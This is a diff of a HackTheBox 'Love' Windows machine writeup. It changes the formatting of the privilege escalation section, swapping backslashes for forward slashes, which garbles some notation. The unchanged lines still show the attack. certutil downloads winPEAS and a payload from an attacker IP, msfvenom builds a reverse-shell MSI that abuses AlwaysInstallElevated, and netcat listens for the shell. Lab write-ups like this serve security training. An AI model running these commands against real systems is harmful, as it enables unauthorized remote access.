@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Love HackTheBox Easy Windows machine writeup covering SQL injection (SQLI),
   Server Side Request Forgery (SSRF), File Upload Abuse, and Exploiting Voting
@@ -217,14 +217,14 @@ certutil.exe -f -urlcache -split http://10.10.14.10/winPEASx64.exe winPeas.exe
 <figure><img src="../../../.gitbook/assets/image (2328).png" alt=""><figcaption></figcaption></figure>
 
 ```powershell
-.\winPEAS.exe
+./winPEAS.exe
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2330).png" alt=""><figcaption></figcaption></figure>
 
 ### Checking AlwaysInstallElevated
 
-The `winPEAS` tool checks various system security settings. We are particularly interested in the `AlwaysInstallElevated` registry key. If this key is set to `1` in `HKLM` (HKEY\ LOCAL\ MACHINE), this indicates that all `.msi` files can be installed with high privileges, which is a vulnerability.
+The `winPEAS` tool checks various system security settings. We are particularly interested in the `AlwaysInstallElevated` registry key. If this key is set to `1` in `HKLM` (HKEY/ LOCAL/ MACHINE), this indicates that all `.msi` files can be installed with high privileges, which is a vulnerability.
 
 <figure><img src="../../../.gitbook/assets/image (2332).png" alt=""><figcaption></figcaption></figure>
 
@@ -238,7 +238,7 @@ To take advantage of this vulnerability, we will create a `.msi` file that, once
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 --platform windows -a x64 -f msi -o reverse.msi
 ```
 
-**Transfer from.msi**\ file After creating the file, we must transfer it to the target machine:
+**Transfer from.msi**/ file After creating the file, we must transfer it to the target machine:
 
 ```bash
 certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
@@ -246,14 +246,14 @@ certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
 
 <figure><img src="../../../.gitbook/assets/image (2333).png" alt=""><figcaption></figcaption></figure>
 
-**Listen to port 443**\
+**Listen to port 443**/
 Before running the `.msi` file, we must listen to the port we have specified. Let's use `nc` (netcat) for this:
 
 ```powershell
 rlwrap nc -nlvp 443
 ```
 
-**Installation command execution**\
+**Installation command execution**/
 Finally, we run the `.msi` file using `msiexec`, which triggers the silent installation:
 
 ```powershell
